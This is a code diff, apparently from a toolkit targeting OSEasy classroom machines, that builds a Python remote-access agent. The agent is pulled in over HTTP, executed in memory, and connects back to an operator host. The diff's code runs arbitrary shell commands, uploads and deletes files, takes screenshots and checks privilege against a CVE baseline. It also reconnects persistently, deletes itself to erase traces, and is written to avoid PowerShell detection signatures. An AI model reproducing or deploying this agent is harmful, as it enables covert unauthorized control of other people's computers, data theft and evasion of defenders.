@@ -1,7 +1,13 @@
 # -*- coding: utf-8 -*-
-"""Python 版 Agent：与 PowerShell 版同一行协议，只是目标端解释器换成 Python。
+"""Python 版目标端脚本：与 PowerShell 版同一行协议，只是解释器换成 Python。
 
-链路不变——仍然由本机 HTTP 分发脚本、9030 killallproc 拉起、目标端主动回连。
+存活语义与 PS 版完全一致（1.29.0）：
+
+  * 主动断开（收到 BYE）→ 回 BYEOK → 删掉自身文件（若这次是落盘执行）→ 退出；
+  * 异常断开（EOF/网络错误）→ 不退，每 RECONNECT 秒重连一次原地址，
+    连上就重新发 HELLO3，等工具箱决定恢复还是补发 BYE。
+
+链路不变：本机 HTTP 分发脚本 → 9030 killallproc 拉起 → 目标端主动回连。
 好处：不依赖 PowerShell 执行策略，脚本里没有 IEX/DownloadString 这类特征串；
 代价：目标机 PATH 里要有 python（本模块支持 auto 探测 python / py -3 / python3）。
 
@@ -9,8 +15,12 @@
 """
 from __future__ import annotations
 
+from oseasy_toolkit.features.agent.templates import PROTO_VERSION, RECONNECT_S
+
 SRV_TOKEN = "__OE_SRV__"
 PORT_TOKEN = "__OE_PORT__"
+VER_TOKEN = "__OE_VER__"
+RECONNECT_TOKEN = "__OE_RECONNECT__"
 
 PY_INTERPS = ("auto", "python", "py -3", "python3")
 
@@ -28,11 +38,11 @@ import time
 
 SRV = __OE_SRV__
 PORT = __OE_PORT__
+VER = "__OE_VER__"
+RECONNECT = __OE_RECONNECT__
 
 
 def _send(sock, line):
-    # 行内容本身都是 ASCII 安全（二进制一律 base64），用 utf-8 只是避免
-    # 非 ASCII 字符在这里抛 UnicodeEncodeError 把整条会话打断
     sock.sendall((line + "\n").encode("utf-8"))
 
 
@@ -56,6 +66,38 @@ def _blob(sock, tag, data):
 
 def _err(sock, text):
     _send(sock, "ERR " + _b64(str(text)))
+
+
+def _self_path():
+    """自己这个脚本的磁盘路径；内存执行时返回空串。
+
+    exec(urlopen(url).read()) 是内存执行，__file__ 要么不存在、要么是 "<string>"，
+    这时候没有任何文件痕迹可删 —— 这正是默认链路。
+    """
+    path = globals().get("__file__") or ""
+    if not path or path in ("<string>", "<stdin>", "-c"):
+        return ""
+    try:
+        if os.path.isfile(path):
+            return path
+    except OSError:
+        pass
+    return ""
+
+
+def _clean_self():
+    """主动断开时的痕迹清理：只删自己。删不掉也不影响退出（可能被占用/无权限）。"""
+    path = _self_path()
+    if not path:
+        return
+    try:
+        os.remove(path)
+    except OSError:
+        try:
+            os.chmod(path, 0o700)
+            os.remove(path)
+        except OSError:
+            pass
 
 
 def _ticks(path):
@@ -90,11 +132,14 @@ def _force_remove_tree(path):
     shutil.rmtree(path, onerror=onerror)
 
 
-def _elev_info():
+def _elev_info(user):
     """身份 / 管理员 / SYSTEM / 构建号+UBR：提权判定与日志都要这四项。
 
     UBR 必须从注册表取 —— platform.version() 一般只有 10.0.19045，没有修订号，
     缺它就无法和 CVE 的修复基线比较（19045.7724 受影响、19045.7725 已修复）。
+
+    user 必须由调用方传进来（1.29.0 修正）：以前这里直接读全局 user，而 user 只在
+    main() 里定义，结果是 ELEV 必抛 NameError —— Python 模式的「提权自检」从来没成过。
     """
     admin = "0"
     build = ubr = 0
@@ -245,6 +290,8 @@ def _shot_png():
     ihdr = struct.pack(">IIBBBBB", w, h, 8, 6, 0, 0, 0)
     return (b"\x89PNG\r\n\x1a\n" + chunk(b"IHDR", ihdr)
             + chunk(b"IDAT", zlib.compress(payload, 6)) + chunk(b"IEND", b""))
+
+
 def _exec(cmd):
     """执行命令并把输出统一成 UTF-8。
 
@@ -252,6 +299,9 @@ def _exec(cmd):
     系统首选编码解、再按 UTF-8 编回去。超时兜底：proc.kill() 之后子进程的孙子
     可能仍持有管道，communicate() 不带超时会永久阻塞，因此必须带超时；
     第二次超时就关掉读端，返回已能拿到的部分。
+
+    120 秒是目标端自己的上限（PS 版没有，见 templates.py 的说明）：客户端已经
+    改成「代理正忙时跳过心跳」，所以两边都不会把长命令误判成掉线。
     """
     try:
         proc = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE,
@@ -279,30 +329,12 @@ def _exec(cmd):
     return text.encode("utf-8", "replace")
 
 
-def main():
-    sock = socket.create_connection((SRV, PORT), timeout=20)
-    sock.settimeout(None)
-    reader = sock.makefile("rb")
-    user = os.environ.get("USERNAME") or os.environ.get("USER") or "?"
-    host = os.environ.get("COMPUTERNAME") or socket.gethostname()
-    sid = "1"
-    if os.name == "nt":
-        try:
-            import ctypes
-            pid = ctypes.c_ulong()
-            ctypes.windll.kernel32.ProcessIdToSessionId(
-                ctypes.windll.kernel32.GetCurrentProcessId(), ctypes.byref(pid))
-            sid = str(pid.value)
-        except Exception:
-            pass
-    # HELLO 必须走 base64：中文用户名/机器名用 ASCII 编码会抛
-    # UnicodeEncodeError，被末尾兜底吞掉后表现为“投放成功但等不到反连”
-    _send(sock, "HELLO64 " + _b64("%s|%s|%s" % (user, sid, host)))
-
+def _serve(sock, reader, user, sid, host):
+    """跑一遍命令循环；收到 BYE 返回 True（调用方据此清理并退出）。"""
     while True:
         raw = reader.readline()
         if not raw:
-            break
+            return False                    # 连接断了：异常断开，交给外层重连
         line = raw.decode("utf-8", "replace").rstrip("\r\n")
         if not line.strip():
             continue
@@ -311,8 +343,10 @@ def main():
         try:
             if cmd == "PING":
                 _send(sock, "PONG " + time.strftime("%Y-%m-%dT%H:%M:%S"))
+            elif cmd == "VER":
+                _send(sock, "VER " + _b64(VER))
             elif cmd == "ELEV":
-                _send(sock, "ELEV " + _b64("|".join(_elev_info())))
+                _send(sock, "ELEV " + _b64("|".join(_elev_info(user))))
             elif cmd == "INFO":
                 info = [user, sid, host, "%s %s" % (sys.platform, sys.version.split()[0])]
                 _send(sock, "INFO " + _b64("|".join(info)))
@@ -369,25 +403,33 @@ def main():
                     continue
                 _send(sock, "READY")
                 got = 0
+                bad = ""
                 try:
                     while True:
                         raw2 = reader.readline()
                         if not raw2:
+                            bad = "connection lost mid-upload"
                             break
                         body = raw2.decode("ascii", "replace").rstrip("\r\n")
                         if body == "DONE":
                             break
                         try:
                             data = base64.b64decode(body)
-                        except Exception:
-                            # 分片坏了，行流已无法继续对齐：直接断开退出，
-                            # 不能再往流里插 ERR
-                            sock.close()
-                            return
+                        except Exception as exc:
+                            bad = "bad chunk: %s" % exc
+                            break
                         fh.write(data)
                         got += len(data)
                 finally:
                     fh.close()
+                if bad:
+                    # 半截文件不能留在目标机（1.29.0）：删掉再报错
+                    try:
+                        os.remove(path)
+                    except OSError:
+                        pass
+                    _err(sock, "上传分片损坏，已删除半成品: %s（%s）" % (path, bad))
+                    continue
                 _send(sock, "PUTOK %d" % got)
             elif cmd == "SHOT":
                 try:
@@ -397,10 +439,6 @@ def main():
             elif cmd == "EXEC":
                 _blob(sock, "XB", _exec(_unb64(parts[1])))
             # ---- 文件操作：与 PowerShell 版同一套语义与同一套文案 ----
-            # 旧版只有「出错就靠外层 except 回 ERR」，三处会假成功：
-            #   ① RM 对**不存在**的路径两个分支都不进，直接 OK（什么都没删也说成功）；
-            #   ② 没有任何终态复核，部分失败要靠库自己抛；
-            #   ③ 目录里全是只读文件时抛 PermissionError，而 PS 的 -Force 能删 —— 两边不一致。
             elif cmd == "MKDIR":
                 path = _unb64(parts[1])
                 try:
@@ -416,7 +454,6 @@ def main():
                 path = _unb64(parts[1])
                 try:
                     if _isdir(path):
-                        # 不要 ignore_errors：删除失败必须回 ERR（PS 版同样回 ERR）
                         _force_remove_tree(path)
                     elif os.path.exists(path):
                         os.remove(path)
@@ -432,8 +469,7 @@ def main():
             elif cmd == "REN":
                 src, dst = _unb64(parts[1]), _unb64(parts[2])
                 try:
-                    # shutil.move 可跨卷（os.replace 跨盘会直接失败）
-                    shutil.move(src, dst)
+                    shutil.move(src, dst)     # 可跨卷（os.replace 跨盘会直接失败）
                 except Exception as exc:
                     _err(sock, "改名/移动失败: %s" % exc)
                     continue
@@ -456,31 +492,77 @@ def main():
                 else:
                     _send(sock, "OK")
             elif cmd == "BYE":
-                break
+                _send(sock, "BYEOK")
+                return True
             else:
                 _err(sock, "unknown command: " + cmd)
         except Exception as exc:
             try:
                 _err(sock, "%s: %s" % (type(exc).__name__, exc))
             except Exception:
-                break
-    sock.close()
+                return False
+
+
+def main():
+    user = os.environ.get("USERNAME") or os.environ.get("USER") or "?"
+    host = os.environ.get("COMPUTERNAME") or socket.gethostname()
+    sid = "1"
+    if os.name == "nt":
+        try:
+            import ctypes
+            pid = ctypes.c_ulong()
+            ctypes.windll.kernel32.ProcessIdToSessionId(
+                ctypes.windll.kernel32.GetCurrentProcessId(), ctypes.byref(pid))
+            sid = str(pid.value)
+        except Exception:
+            pass
+    while True:
+        try:
+            sock = socket.create_connection((SRV, PORT), timeout=20)
+        except OSError:
+            # 连不上（工具箱可能已退出/还没起来）：保活，等它回来
+            time.sleep(RECONNECT)
+            continue
+        sock.settimeout(None)
+        reader = sock.makefile("rb")
+        # HELLO 必须走 base64：中文用户名/机器名用 ASCII 编码会抛 UnicodeEncodeError，
+        # 被兜底吞掉后表现为「投放成功但等不到反连」
+        _send(sock, "HELLO3 " + _b64("%s|%s|%s|%s" % (VER, user, sid, host)))
+        bye = False
+        try:
+            bye = _serve(sock, reader, user, sid, host)
+        except Exception:
+            bye = False
+        finally:
+            try:
+                sock.close()
+            except Exception:
+                pass
+        if bye:
+            # 主动断开：先清理痕迹（内存执行时无文件可删）再退出
+            _clean_self()
+            return
+        # 异常断开：保活重连，等工具箱回来决定恢复还是放弃
+        time.sleep(RECONNECT)
 
 
 try:
     main()
 except Exception:
     # 静默退出是历史行为（HELLO 的中文用户名曾在这里被整段吞掉，表现为
-    # “投放成功但永远等不到反连”）；排查时设环境变量 OE_DEBUG=1 打印栈
+    # "投放成功但永远等不到反连"）；排查时设环境变量 OE_DEBUG=1 打印栈
     if os.environ.get("OE_DEBUG"):
         import traceback
         traceback.print_exc()
 '''
 
 
-def build_py_script(srv, port):
-    """把回连地址/端口注入 Python 版脚本，返回字节。"""
-    text = AGENT_PY.replace(SRV_TOKEN, repr(str(srv))).replace(PORT_TOKEN, str(int(port)))
+def build_py_script(srv, port, reconnect=RECONNECT_S, version=PROTO_VERSION):
+    """把回连地址/端口/版本/重连间隔注入 Python 版脚本，返回字节。"""
+    text = (AGENT_PY.replace(SRV_TOKEN, repr(str(srv)))
+            .replace(PORT_TOKEN, str(int(port)))
+            .replace(VER_TOKEN, str(version))
+            .replace(RECONNECT_TOKEN, str(int(reconnect))))
     return text.encode("utf-8")
 
 
@@ -498,8 +580,8 @@ def build_py_cmd3(http_host, http_port, interp="auto", path="/agent.py",
                   ps_path=None, exe=""):
     r"""构造在目标机拉起 Python 版 Agent 的 cmd3（单行，适配 kill3.bat）。
 
-    interp=auto 时按 PY_AUTO_ORDER 依次尝试，命中即执行（cmd 的 || 只在
-    上一条失败时才继续）。
+    interp=auto 时按 PY_AUTO_ORDER 依次尝试，命中即执行（cmd 的 || 只在上一条失败
+    时才继续）。
 
     ps_path 给定时追加一条 PowerShell 兜底命令：Python 脚本用 py2 执行会在
     import urllib.request 处直接失败，整条链走完仍然没人执行时，至少还能用
@@ -533,6 +615,3 @@ def build_py_launcher(http_host, http_port, path="/agent.py"):
     return '%s -c "%s"' % ("python", _py_code("http://%s:%d%s"
                                              % (http_host, int(http_port), path)))
 
-
-# 诊断 python 环境的能力已搬到 features/agent/probe.py：那里的目标端脚本把结果
-# **回传**本机并由界面直接判读，不再要求人工去目标机翻文本文件。
